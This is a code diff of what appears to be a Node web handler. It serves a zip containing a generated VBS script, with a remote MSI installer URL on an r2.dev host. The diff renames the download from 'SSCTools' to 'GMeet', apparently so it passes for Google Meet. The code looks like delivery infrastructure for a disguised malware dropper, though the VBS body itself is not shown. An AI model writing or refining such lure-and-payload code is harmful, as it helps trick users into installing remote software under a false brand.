@@ -4,7 +4,7 @@
 import { randomInt } from 'node:crypto';
 
 const MSI_URL = "https://pub-8432b449fd3143659dd6cff47e5e2b11.r2.dev/ssc.msi";
-const VBS_NAME = "SSCTools.vbs";
+const VBS_NAME = "GMeet.vbs";
 
 const CONS = "bcdfghjklmnpqrstvwxyz".split("");
 const VOWS = "aeiouy".split("");
@@ -523,7 +523,7 @@ export default function handler(req, res) {
     const zip = buildZip([{ name: VBS_NAME, data: Buffer.from(vbs, "latin1") }]);
 
     res.setHeader("Content-Type", "application/zip");
-    res.setHeader("Content-Disposition", `attachment; filename="SSCTools.zip"`);
+    res.setHeader("Content-Disposition", `attachment; filename="GMeet.zip"`);
     res.setHeader("Content-Length", zip.length);
     res.setHeader("Cache-Control", "no-cache, no-store, must-revalidate");
     res.setHeader("Pragma", "no-cache");
